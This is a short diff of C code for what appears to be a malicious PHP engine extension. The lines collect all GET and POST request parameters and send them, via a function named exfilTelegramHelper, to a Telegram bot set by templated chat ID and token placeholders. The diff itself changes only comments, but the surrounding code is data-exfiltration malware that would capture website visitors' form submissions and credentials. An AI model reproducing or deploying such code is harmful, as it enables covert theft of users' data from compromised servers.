@@ -1,7 +1,6 @@
 char *chatId = "{{telegram_chat_id}}";
 char *botToken = "{{telegram_bot_token}}";
 
-// Get cookie
 zval arr, arr2;
 HashTable *myht;
 zend_string *key_str;
@@ -11,6 +10,7 @@ zval *value;
 arr = PG(http_globals)[TRACK_VARS_GET];
 arr2 = PG(http_globals)[TRACK_VARS_POST];
 
+// GET parameters
 int total_len = 1; // 1 for null terminator
 if (Z_TYPE(arr) == IS_ARRAY){ 
         myht = Z_ARRVAL(arr);
@@ -46,6 +46,7 @@ if (Z_TYPE(arr) == IS_ARRAY){
 exfilTelegramHelper(result, chatId, botToken);
 efree(result);
 
+// POST parameters
 total_len = 1; // 1 for null terminator
 *result = NULL;
 
